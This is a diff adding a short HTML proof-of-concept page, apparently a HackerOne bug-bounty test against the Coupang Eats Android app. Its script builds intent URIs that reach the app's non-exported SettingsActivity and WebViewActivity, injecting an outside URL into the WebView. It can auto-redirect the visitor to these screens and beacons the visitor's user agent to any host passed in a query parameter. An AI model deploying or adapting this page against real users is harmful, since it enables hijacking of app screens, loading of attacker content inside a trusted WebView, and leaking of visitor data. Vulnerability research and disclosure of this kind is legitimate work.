@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex,nofollow">
+<title>intent test</title>
+<style>body{font:15px/1.4 sans-serif;margin:16px;word-break:break-all}a{display:block;margin:14px 0;padding:12px;background:#eef;border-radius:8px}pre{background:#f3f3f3;padding:8px;white-space:pre-wrap}</style></head>
+<body>
+<h3>intent test</h3>
+<p>Security research test page (HackerOne researcher root_geek280). Opens app screens only; no data is changed.</p>
+<pre id="env"></pre>
+<div id="links"></div>
+<script>
+(function () {
+  var P = ['com','coupang','mobile','eats'].join('.');
+  var qs = new URLSearchParams(location.search), x = qs.get('x') || '';
+  var target = location.origin + location.pathname.replace(/i\.html$/, 'n.html') + '?via=intent' + (x ? '&x=' + encodeURIComponent(x) : '');
+  var L = [
+    ['1: non-exported SettingsActivity', 'intent:#Intent;component=' + P + '/com.coupang.mobile.user.settings.SettingsActivity;end'],
+    ['2: non-exported WebViewActivity + url extra', 'intent:#Intent;component=' + P + '/com.coupang.mobile.eatswebview.view.WebViewActivity;S.webview.encodeurl=' + encodeURIComponent(target) + ';end']
+  ];
+  document.getElementById('env').textContent = 'origin: ' + location.origin + '\nUA: ' + navigator.userAgent + '\nmessageHandlers: ' + typeof window['message' + 'Handlers'];
+  var box = document.getElementById('links');
+  L.forEach(function (it, i) { var a = document.createElement('a'); a.href = it[1]; a.id = 'l' + (i + 1); a.textContent = it[0] + '  ->  ' + it[1]; box.appendChild(a); });
+  var auto = qs.get('auto');
+  if (auto && document.getElementById('l' + auto)) setTimeout(function () { location.href = document.getElementById('l' + auto).href; }, 1500);
+  if (x) { try { new Image().src = x + (x.indexOf('?') < 0 ? '?' : '&') + 'k=i_loaded&d=' + encodeURIComponent(navigator.userAgent); } catch (e) {} }
+})();
+</script>
+</body></html>
